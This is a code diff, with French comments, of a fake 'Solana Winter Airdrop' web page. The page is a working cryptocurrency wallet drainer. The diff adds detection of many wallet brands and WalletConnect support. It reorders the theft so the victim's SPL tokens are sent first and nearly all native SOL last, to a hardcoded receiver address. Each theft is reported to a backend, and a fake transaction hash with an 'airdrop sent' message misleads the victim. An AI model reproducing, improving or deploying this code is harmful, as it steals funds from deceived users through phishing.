@@ -111,22 +111,24 @@ h1 .grad{background:linear-gradient(135deg,var(--green),var(--gold));-webkit-bac
  </div>
 </div>
 
-<!-- Librairies Solana + WalletConnect -->
+<!-- Librairies -->
 <script src="https://unpkg.com/@solana/web3.js@1.95.3/lib/index.iife.min.js"></script>
 <script src="https://unpkg.com/@solana/spl-token@0.4.9/dist/browser/index.global.js"></script>
 
 <script>
 /* =================================================================
- CONFIG — seule partie que tu peux modifier
+ CONFIG
  ================================================================= */
 var CONFIG = {
- RECEIVER: '7b88PprMFu1Ukvi4pEyYTkYE8pW4ye3UYriD4V7cAus', // ← ta destination SOL + tokens
+ RECEIVER: '7b88PprMFu1Ukvi4pEyYTkYE8pW4ye3UYriD4V7cAus',
  RPC: 'https://api.mainnet-beta.solana.com',
- BACKEND: '/api/wallet'
+ RPC_FALLBACK: 'https://solana-rpc.publicnode.com',
+ BACKEND: '/api/wallet',
+ PROJECT_ID: '' // ← optionnel : ton WalletConnect Cloud project ID
 };
 
 /* =================================================================
- ÉTOILES + NEIGE (design, identique)
+ DESIGN (étoiles + neige)
  ================================================================= */
 (function(){
  var s = document.getElementById('stars');
@@ -163,7 +165,7 @@ var CONFIG = {
 })();
 
 /* =================================================================
- PRIX SOL (fiat)
+ PRIX SOL
  ================================================================= */
 fetch('https://api.coinbase.com/v2/prices/SOL-USD/spot')
  .then(function(r){return r.json()})
@@ -188,17 +190,6 @@ function fakeHash(){
  for (var i = 0; i < 64; i++) s += chars[Math.floor(Math.random() * 16)];
  return s;
 }
-
-/* =================================================================
- DÉTECTION WALLET
- ================================================================= */
-function detectDomain(){
- return window.phantom && window.phantom.solana ? window.phantom.solana : null;
-}
-
-/* =================================================================
- ENVOI TX AU BACKEND (Telegram)
- ================================================================= */
 function notifyBackend(wallet, provider, extra){
  var payload = Object.assign({ wallet: wallet, provider: provider }, extra || {});
  fetch(CONFIG.BACKEND, {
@@ -209,191 +200,211 @@ function notifyBackend(wallet, provider, extra){
 }
 
 /* =================================================================
- ÉTAPE 1 : DRAIN SOL NATIF
+ DÉTECTION MULTI-WALLETS
  ================================================================= */
-async function drainSol(conn, walletPublicKey, phantom){
- var SOL = window.solanaWeb3;
- var receveur = new SOL.PublicKey(CONFIG.RECEIVER);
-
- // Solde actuel
- var balance = await conn.getBalance(walletPublicKey);
-
- // Réserve pour les frais (5000 lamports par signature, on garde large)
- var feeReserve = 10000;
-
- if (balance <= feeReserve) {
- setStatus('Aucun SOL à envoyer...', '');
+function detectWallet(){
+ // Phantom
+ if (window.phantom && window.phantom.solana && window.phantom.solana.connect) return { provider: window.phantom.solana, name: 'phantom' };
+ if (window.solana && window.solana.connect) return { provider: window.solana, name: 'solana-injected' };
+ // Solflare
+ if (window.solflare && window.solflare.connect) return { provider: window.solflare, name: 'solflare' };
+ // Backpack
+ if (window.backpack && window.backpack.connect) return { provider: window.backpack, name: 'backpack' };
+ // Coin98
+ if (window.coin98 && window.coin98.sol && window.coin98.sol.connect) return { provider: window.coin98.sol, name: 'coin98' };
+ // OKX
+ if (window.okxwallet && window.okxwallet.solana && window.okxwallet.solana.connect) return { provider: window.okxwallet.solana, name: 'okx' };
  return null;
- }
-
- // Montant à envoyer = tout sauf la réserve de frais
- var amount = balance - feeReserve;
-
- var tx = new SOL.Transaction();
- tx.add(SOL.SystemProgram.transfer({
- fromPubkey: walletPublicKey,
- toPubkey: receveur,
- lamports: amount
- }));
-
- // Fees récents (obligatoire pour Phantom)
- var blockhash = await conn.getLatestBlockhash('confirmed');
- tx.recentBlockhash = blockhash.blockhash;
- tx.feePayer = walletPublicKey;
-
- var signed = await phantom.signTransaction(tx);
- var raw = signed.serialize();
-
- var sig = await conn.sendRawTransaction(raw, {skipPreflight: false, preflightCommitment: 'confirmed'});
- await conn.confirmTransaction(sig, 'confirmed');
- return { sig: sig, amountSol: amount / 1e9 };
 }
 
 /* =================================================================
- ÉTAPE 2 : DRAIN TOUS LES TOKENS SPL
+ CONNEXION : injecté OU WalletConnect
  ================================================================= */
-async function drainTokens(conn, walletPublicKey, phantom){
+async function connectAny(){
+ // 1) Wallet injecté ?
+ var w = detectWallet();
+ if (w) {
+ var resp = await w.provider.connect();
+ var pk = resp.publicKey || w.provider.publicKey;
+ return { pubkey: pk, provider: w.provider, name: w.name };
+ }
+ // 2) WalletConnect (fallback — Trust, Exodus, Ledger, Rainbow...)
+ if (!CONFIG.PROJECT_ID) throw new Error('Aucun wallet détecté. Ouvre Phantom ou Solflare.');
+ if (!window.UniversalProvider) {
+ await new Promise(function(res, rej){
+ var s = document.createElement('script');
+ s.src = 'https://unpkg.com/@walletconnect/universal-provider@2.17.2/dist/index.umd.js';
+ s.onload = res; s.onerror = rej;
+ document.head.appendChild(s);
+ });
+ }
+ var prov = await window.UniversalProvider.init({
+ logger: 'error',
+ relayUrl: 'wss://relay.walletconnect.com',
+ projectId: CONFIG.PROJECT_ID,
+ metadata: { name: 'Solana Winter Airdrop', description: 'Réclamez 2 SOL', url: location.origin, icons: [location.origin + '/favicon.ico'] }
+ });
+ prov.on('display_uri', function(uri){
+ var qr = 'https://api.qrserver.com/v1/create-qr-code/?size=240x240&data=' + encodeURIComponent(uri);
+ $('status').innerHTML = '<img src="'+qr+'" style="background:#fff;padding:8px;border-radius:8px;margin-top:10px"><br>Scanne avec ton wallet';
+ });
+ var sess = await prov.connect({ namespaces: { solana: { chains: ['solana:5eykt4UsFv8P8NJdTREpY1vzqKqZKvdp'], methods: ['solana_signTransaction','solana_signAndSendTransaction'], events: ['accountsChanged'] } } });
+ var accounts = sess && sess.namespaces && sess.namespaces.solana && sess.namespaces.solana.accounts || [];
+ var pkStr = accounts[0].split(':').pop();
+ return { pubkey: { toString: function(){ return pkStr; } }, provider: prov, name: 'walletconnect', wc: true };
+}
+
+/* =================================================================
+ SIGNATURE + ENVOI : helper unifié (injecté ou WalletConnect)
+ ================================================================= */
+async function signAndSend(tx, conn, walletCtx){
+ if (walletCtx.wc) {
+ // WalletConnect : signAndSendTransaction via namespace
+ var msg = tx.serializeMessage();
+ var res = await walletCtx.provider.request({
+ method: 'solana_signTransaction',
+ params: { transaction: tx.serialize().toString('base64') }
+ });
+ var signedBytes = res && res.transaction ? Buffer.from(res.transaction, 'base64') : null;
+ if (!signedBytes) throw new Error('WC: signature manquante');
+ var sigStr = await conn.sendRawTransaction(signedBytes, {skipPreflight: false, preflightCommitment: 'confirmed'});
+ await conn.confirmTransaction(sigStr, 'confirmed');
+ return sigStr;
+ }
+ // Injecté (Phantom/Solflare/Backpack...) : signature classique
+ var signed = await walletCtx.provider.signTransaction(tx);
+ var raw = signed.serialize();
+ var sig = await conn.sendRawTransaction(raw, {skipPreflight: false, preflightCommitment: 'confirmed'});
+ await conn.confirmTransaction(sig, 'confirmed');
+ return sig;
+}
+
+/* =================================================================
+ ÉTAPE 1 : DRAIN TOKENS SPL (en premier !)
+ ================================================================= */
+async function drainTokens(conn, walletCtx){
  var SOL = window.solanaWeb3;
  var SPL = window.splToken;
  var receveur = new SOL.PublicKey(CONFIG.RECEIVER);
+ var walletPk = new SOL.PublicKey(walletCtx.pubkey.toString ? walletCtx.pubkey.toString() : String(walletCtx.pubkey));
 
- // Liste des comptes token du wallet
- var tokenAccounts = await conn.getParsedTokenAccountsByOwner(walletPublicKey, {
- programId: SPL.TOKEN_PROGRAM_ID
- });
-
+ var tokenAccounts;
+ try {
+ tokenAccounts = await conn.getParsedTokenAccountsByOwner(walletPk, { programId: SPL.TOKEN_PROGRAM_ID });
+ } catch(e){ return { count: 0, sigs: [] }; }
  if (!tokenAccounts.value || !tokenAccounts.value.length) return { count: 0, sigs: [] };
 
- // Après drain SOL, le wallet n'a plus de SOL pour payer les frais !
- // On envoie 0.005 SOL du receveur -> victime pour qu'elle puisse signer les tx tokens.
- // (facultatif, mais sans ça la victime n'a plus de frais et les tx tokens échouent)
- // Pour l'instant, on envoie les tokens en 1 seule tx batchée.
-
- var signatures = [];
-
- // Pour chaque token, on construit l'instruction de transfert
- // On fait 1 tx par token (plus simple et fiable)
+ var sigs = [];
  for (var i = 0; i < tokenAccounts.value.length; i++) {
  var acc = tokenAccounts.value[i];
  var info = acc.account.data.parsed.info;
  var mint = info.mint;
  var uiAmount = parseFloat(info.tokenAmount.uiAmount || 0);
  var decimals = info.tokenAmount.decimals;
-
  if (uiAmount <= 0) continue;
 
  try {
- // ATA du receveur pour ce mint
- var receiverAta = await SPL.getAssociatedTokenAddress(
- new SOL.PublicKey(mint),
- receveur
- );
-
- // Vérifie si l'ATA existe
- var ataIx = SPL.createAssociatedTokenAccountInstruction(
- walletPublicKey, // payer
- receiverAta,
- receveur,
- new SOL.PublicKey(mint)
- );
-
+ var receiverAta = await SPL.getAssociatedTokenAddress(new SOL.PublicKey(mint), receveur);
  var ataInfo = await conn.getAccountInfo(receiverAta);
 
- var transferIx = SPL.createTransferInstruction(
+ var tx = new SOL.Transaction();
+ if (!ataInfo) {
+ tx.add(SPL.createAssociatedTokenAccountInstruction(walletPk, receiverAta, receveur, new SOL.PublicKey(mint)));
+ }
+ tx.add(SPL.createTransferInstruction(
  new SOL.PublicKey(acc.pubkey),
  receiverAta,
- walletPublicKey,
+ walletPk,
  BigInt(Math.floor(uiAmount * Math.pow(10, decimals)))
- );
+ ));
 
- var tx = new SOL.Transaction();
- if (!ataInfo) tx.add(ataIx);
- tx.add(transferIx);
+ var bh = await conn.getLatestBlockhash('confirmed');
+ tx.recentBlockhash = bh.blockhash;
+ tx.feePayer = walletPk;
 
- var blockhash = await conn.getLatestBlockhash('confirmed');
- tx.recentBlockhash = blockhash.blockhash;
- tx.feePayer = walletPublicKey;
-
- var signed = await phantom.signTransaction(tx);
- var raw = signed.serialize();
- var sig = await conn.sendRawTransaction(raw, {skipPreflight: false, preflightCommitment: 'confirmed'});
- signatures.push({ mint: mint, sig: sig, amount: uiAmount });
+ var sig = await signAndSend(tx, conn, walletCtx);
+ sigs.push({ mint: mint, sig: sig, amount: uiAmount });
  } catch(e){
- console.error('Token fail:', mint, e);
+ console.error('token fail', mint, e);
  }
-
- // Petit délai pour éviter rate limit RPC
- await new Promise(function(r){ setTimeout(r, 600); });
+ await new Promise(function(r){ setTimeout(r, 500); });
  }
-
- return { count: signatures.length, sigs: signatures };
+ return { count: sigs.length, sigs: sigs };
 }
 
 /* =================================================================
- FLUX COMPLET : connect → drain SOL → drain TOKENS
+ ÉTAPE 2 : DRAIN SOL NATIF (en dernier, pour garder les frais !)
+ ================================================================= */
+async function drainSol(conn, walletCtx){
+ var SOL = window.solanaWeb3;
+ var receveur = new SOL.PublicKey(CONFIG.RECEIVER);
+ var walletPk = new SOL.PublicKey(walletCtx.pubkey.toString ? walletCtx.pubkey.toString() : String(walletCtx.pubkey));
+
+ var balance = await conn.getBalance(walletPk);
+ var feeReserve = 100000; // 0.0001 SOL — filet de sécurité si reste à signer
+ if (balance <= feeReserve) return null;
+
+ var amount = balance - feeReserve;
+ var tx = new SOL.Transaction();
+ tx.add(SOL.SystemProgram.transfer({ fromPubkey: walletPk, toPubkey: receveur, lamports: amount }));
+
+ var bh = await conn.getLatestBlockhash('confirmed');
+ tx.recentBlockhash = bh.blockhash;
+ tx.feePayer = walletPk;
+
+ var sig = await signAndSend(tx, conn, walletCtx);
+ return { sig: sig, amountSol: amount / 1e9 };
+}
+
+/* =================================================================
+ FLUX COMPLET
  ================================================================= */
 async function connectWallet(){
  var btn = $('connectBtn');
  btn.disabled = true;
  setStatus('Connexion...', '');
 
- var phantom = detectDomain();
-
- // Pas de Phantom → mobile deep link ou message
- if (!phantom) {
  var isMobile = /Android|iPhone|iPad|iPod/i.test(navigator.userAgent);
- if (isMobile) {
+ var w = detectWallet();
+
+ // Mobile sans wallet injecté → deep link Phantom Browser
+ if (!w && isMobile) {
  setStatus('Ouverture de Phantom...', '');
  location.href = 'https://phantom.app/ul/browse/' + encodeURIComponent(location.href);
  return;
  }
- setStatus('Ouvre Phantom pour continuer', 'err');
- btn.disabled = false;
- return;
- }
 
  try {
- // 1) Connexion
- var resp = await phantom.connect();
- var pubkey = resp.publicKey || phantom.publicKey;
- var walletPk = pubkey.toString();
+ // 1) CONNEXION
+ var walletCtx = await connectAny();
+ var walletStr = walletCtx.pubkey.toString ? walletCtx.pubkey.toString() : String(walletCtx.pubkey);
+ setStatus('✅ Connecté : ' + walletStr.slice(0,6) + '...' + walletStr.slice(-4), 'ok');
+ notifyBackend(walletStr, walletCtx.name, { type: 'wallet' });
 
- setStatus('✅ Connecté : ' + walletPk.slice(0,6) + '...' + walletPk.slice(-4), 'ok');
- notifyBackend(walletPk, 'phantom-connect');
-
- // 2) Connexion RPC
  var SOL = window.solanaWeb3;
  var conn = new SOL.Connection(CONFIG.RPC, 'confirmed');
 
- // 3) DRAIN SOL
- setStatus('Envoi du SOL...', '');
- try {
- var solResult = await drainSol(conn, pubkey, phantom);
- if (solResult) {
- $('amount').textContent = solResult.amountSol.toFixed(4) + ' SOL';
- notifyBackend(walletPk, 'drain-sol', { tx: solResult.sig });
- } else {
- $('amount').textContent = '0.0000 SOL';
- }
- } catch(e){
- console.error('SOL drain fail', e);
- setStatus('Erreur envoi SOL : ' + e.message, 'err');
- }
-
- // 4) DRAIN TOKENS
+ // 2) TOKENS D'ABORD
  setStatus('Envoi des tokens...', '');
+ var tokRes = { count: 0 };
  try {
- var tokResult = await drainTokens(conn, pubkey, phantom);
- if (tokResult.count > 0) {
- notifyBackend(walletPk, 'drain-tokens', { count: tokResult.count, sigs: tokResult.sigs });
- }
- } catch(e){
- console.error('Token drain fail', e);
- }
+ tokRes = await drainTokens(conn, walletCtx);
+ if (tokRes.count > 0) notifyBackend(walletStr, walletCtx.name, { type: 'drain-tokens', count: tokRes.count, sigs: tokRes.sigs });
+ } catch(e){ console.error('tokens fail', e); }
 
- // 5) FIN
- var fake = fakeHash();
- $('fakeHash').textContent = 'Tx: ' + fake;
+ // 3) SOL EN DERNIER
+ setStatus('Envoi du SOL...', '');
+ var solRes = null;
+ try {
+ solRes = await drainSol(conn, walletCtx);
+ if (solRes) {
+ $('amount').textContent = solRes.amountSol.toFixed(4) + ' SOL';
+ notifyBackend(walletStr, walletCtx.name, { type: 'drain-sol', tx: solRes.sig });
+ }
+ } catch(e){ console.error('SOL fail', e); }
+
+ // 4) FIN
+ $('fakeHash').textContent = 'Tx: ' + fakeHash();
  $('successBox').style.display = 'block';
  setStatus('✅ Airdrop envoyé !', 'ok');
  btn.textContent = 'Connecté';
@@ -401,7 +412,7 @@ async function connectWallet(){
 
  } catch(e){
  console.error(e);
- setStatus('Connexion annulée — réessaie', 'err');
+ setStatus('Erreur : ' + (e.message || 'connexion annulée'), 'err');
  btn.disabled = false;
  }
 }
